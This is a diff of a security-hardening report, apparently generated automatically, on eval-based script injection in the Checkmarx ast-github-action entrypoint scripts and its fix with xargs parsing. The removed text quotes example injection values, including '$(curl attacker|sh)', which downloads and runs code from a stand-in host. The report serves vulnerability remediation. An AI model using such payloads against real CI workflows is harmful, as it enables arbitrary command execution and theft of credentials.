@@ -10,20 +10,34 @@
 
 **Harden Agent Version:** `2`
 
-Action **Checkmarx--ast-github-action/2.3.47** was hardened automatically. 1 finding(s) were identified and resolved across 1 iteration(s).
+Action **Checkmarx--ast-github-action/2.3.47** was hardened automatically. 3 finding(s) were identified and resolved across 1 iteration(s).
 
 ## Findings Fixed
 
 ### script-injection (severity: high)
 
-The Docker entrypoint script (/app/entrypoint.sh) sources scripts that pass workflow-controlled input values through eval. The values come from the action inputs global_params, scan_params, additional_params, utils_params and results_params, which reach the scripts as env vars. The variable is expanded inside a double-quoted eval string, so eval parses it a second time. A value such as '$(curl attacker|sh)' or 'x); id; (' therefore runs arbitrary commands in the container. Offending lines: scripts/scan.sh:9 `eval "global_arr=(${GLOBAL_PARAMS})"`, scripts/scan.sh:16 `eval "scan_arr=(${SCAN_PARAMS})"`, scripts/scan.sh:24 `eval "scan_arr=(${ADDITIONAL_PARAMS})"`, scripts/results.sh:10 `eval "results_arr=(${RESULTS_PARAMS})"`, scripts/pr_decoration.sh:9 `eval "utils_arr=(${UTILS_PARAMS})"`. Fix: split the values into arrays without eval, for example with `read -r -a arr <<< "$VAR"` or xargs-style parsing.
+Rule (a)/(b), entrypoint script evaluating input data: scripts/scan.sh runs workflow-supplied inputs through eval. Lines: `eval "global_arr=(${GLOBAL_PARAMS})"` (line 9), `eval "scan_arr=(${SCAN_PARAMS})"` (line 16) and `eval "scan_arr=(${ADDITIONAL_PARAMS})"` (line 24). These env vars are filled straight from inputs.global_params, inputs.scan_params and inputs.additional_params. The shell evaluates any $(...), backticks, ; and similar metacharacters in those values, so arbitrary commands can run in the container.
 
 Locations:
 
 - `scripts/scan.sh:9`
 - `scripts/scan.sh:16`
 - `scripts/scan.sh:24`
+
+### script-injection (severity: high)
+
+Rule (a)/(b), entrypoint script evaluating input data: scripts/results.sh line 10 has `eval "results_arr=(${RESULTS_PARAMS})"`. RESULTS_PARAMS comes from inputs.results_params, and the shell evaluates any command substitution or metacharacters in it.
+
+Locations:
+
 - `scripts/results.sh:10`
+
+### script-injection (severity: high)
+
+Rule (a)/(b), entrypoint script evaluating input data: scripts/pr_decoration.sh line 9 has `eval "utils_arr=(${UTILS_PARAMS})"`. UTILS_PARAMS comes from inputs.utils_params, and the shell evaluates any command substitution or metacharacters in it.
+
+Locations:
+
 - `scripts/pr_decoration.sh:9`
 
 ## Iteration Notes
@@ -34,5 +48,5 @@ Locations:
 
 **Notes:**
 
-Removed all five `eval "arr=(${VAR})"` lines from scripts/scan.sh, scripts/results.sh and scripts/pr_decoration.sh. They now call a new helper, scripts/split_params.sh (already copied into the image by the existing `COPY scripts /app/scripts/`). The helper splits the value the way a shell would, keeping single- and double-quoted groups together, by piping it through `xargs -r printf '%s\0'` into a `read -d ''` loop. It nothing in the value gets run: `$(...)`, backticks, `;` and `)` are passed as plain text. If a quote is left unmatched, the helper checks with `xargs -r true` first, then reports the problem and exits. Each variable is checked for emptiness on its own before splitting, so an empty input adds no arguments. The scripts stay bash and the shebangs are unchanged. Not tested; the Dockerfile shows no bash install of its own, so this assumes the checkmarx/ast-cli base image provides bash and xargs, as the existing `#!/bin/bash` scripts already require. Behaviour change: variable references inside these parameter strings (such as ${GITHUB_WORKSPACE}) are no longer expanded and now reach the CLI as literal text.
+Replaced `eval "arr=(${PARAMS})"` in scripts/scan.sh (GLOBAL_PARAMS, SCAN_PARAMS, ADDITIONAL_PARAMS), scripts/results.sh (RESULTS_PARAMS) and scripts/pr_decoration.sh (UTILS_PARAMS). The new code splits each value with xargs, which respects quotes (`printf '%s' "$VAR" | xargs -r sh -c 'printf "%s\0" "$@"' sh`), and reads the pieces into a bash array with a `while read -d ''` loop. Quoted arguments still come through as single arguments, as they did with eval, but `$(...)`, backticks, `;` and the like now reach the cx CLI as plain text instead of running. If a value has an unmatched quote, the script prints an error and exits 1 so arguments aren't silently dropped. Upstream's eval would have hit a syntax error and carried on, so this is stricter than upstream. The error message doesn't print the value, because these params may hold credentials. Bash is assumed to be in the image, since the entrypoint already runs under #!/bin/bash, so I left the shebangs and the Dockerfile alone. This hasn't been run or tested.
 
